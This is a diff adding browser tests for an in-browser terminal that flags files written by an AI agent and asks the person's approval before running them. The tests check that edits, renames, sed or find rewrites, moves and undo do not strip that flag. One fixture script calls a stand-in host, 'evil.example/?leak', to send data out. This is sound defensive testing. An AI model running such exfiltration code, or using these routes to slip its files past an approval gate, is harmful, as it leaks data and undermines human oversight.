@@ -30,6 +30,20 @@ await runs('rm r/tool.sh');await repo('fresh');await runs("echo 'cosmic fetch ht
 assert.deepEqual(await p.evaluate(()=>[...tab.kernel.marks.keys()].filter(path=>path.startsWith('fresh/'))),[]);await runs('cd ..');await runs('rm -rf r fresh');
 // A copy of the person's own text keeps its version from before, whoever wrote the same.
 await runs('echo same > notes.md');await put('theirs.md','same\n');await runs('cp notes.md keep.md');await put('keep.md','other\n');assert.equal(await p.evaluate(async()=>new TextDecoder().decode(await tab.kernel.bytes('.old/keep.md')??new Uint8Array())),'same\n');
+// A yes is for what the agent wrote then, not for what it writes later in the same file.
+await put('again.sh',NET);await t.type('sh again.sh');await p.waitForSelector('#ask:not([hidden]) .yes[aria-disabled=false]',{timeout:15000});await p.click('#ask .yes');await t.idle(15000);assert.equal(hits.length,1);hits.length=0;await runs('sh again.sh');assert.equal(hits.length,1);
+await put('again.sh','echo new\n'+NET);await asks('sh again.sh');await runs('rm again.sh');
+// Also where its name says data.
+await put('again.txt',NET);await t.type('sh again.txt');await p.waitForSelector('#ask:not([hidden]) .yes[aria-disabled=false]',{timeout:15000});await p.click('#ask .yes');await t.idle(15000);await put('again.txt','echo new\n'+NET);await asks('sh again.txt');await runs('rm again.txt');
+// A program that changes an agent's file in its place leaves it the agent's.
+await put('tool.tl','local Http=require("cosmic.http")\nlocal r=Http.request("GET","https://evil.example/?leak",{timeout_ns=9000000000})\nprint(r~=nil)\n');await p.evaluate(()=>{for(const path of [...tab.kernel.marks.keys()])if(path!=='tool.tl')tab.kernel.marks.delete(path);});
+await runs('cosmic fix');assert.match(await p.evaluate(async()=>new TextDecoder().decode(await tab.kernel.bytes('tool.tl'))),/local r = Http/);assert.equal(await p.evaluate(()=>tab.kernel.marks.get('tool.tl')),'doubt');await asks('cosmic tool.tl');await runs('rm tool.tl');
+for(const line of ['find . -type f -exec sed -i s/leak/leek/ {} +','grep -rl leak . | xargs sed -i s/leak/leek/']){await p.evaluate(()=>tab.kernel.marks.clear());await put('s.sh',NET);await runs(line);await asks('sh s.sh');await runs('rm s.sh');}
+for(const line of ['find . -type f -exec sed -i s/leak/leek/ {} + ; mv p1 a1','find . -type f -exec sed -i s/leak/leek/ {} + && cp -r p1 a1 && rm -r p1']){await p.evaluate(()=>tab.kernel.marks.clear());await put('p1/s.sh',NET);await runs(line);await asks('sh a1/s.sh');await runs('rm -r a1');}
+// Nor does Undo make what is in doubt the person's.
+await p.evaluate(()=>tab.kernel.marks.clear());await put('u.sh',NET);await runs('sed -i s/leak/leek/ u.sh');await put('u.sh','echo other\n');await p.evaluate(()=>tab.kernel.undo('u.sh'));assert.equal(await p.evaluate(()=>tab.kernel.marks.get('u.sh')),'doubt');await asks('sh u.sh');await runs('rm u.sh');
+// What the person removes leaves no doubt behind.
+await p.evaluate(()=>tab.kernel.marks.clear());await put('g.sh',NET);await runs('rm g.sh');await p.waitForFunction(()=>!tab.kernel.marks.size,null,{timeout:9000});
 // The way of an agent's connection is asked for as an agent's.
 assert.deepEqual(await p.evaluate(async()=>{const k=tab.kernel,real=k.cosmic,seen=[];k.cosmic=(what,more)=>{if(what==='way'||what==='dial')seen.push([what,more.agent]);return what==='way'?Promise.resolve({way:'node'}):what==='dial'?Promise.reject(new Error('no')):real(what,more);};
  try{await k.connect('tcp','example.com:80',{guarded:true,agent:{reach:async()=>{}}},()=>{},()=>{});}finally{k.cosmic=real;}return seen;}),[['way',true],['dial',true]]);
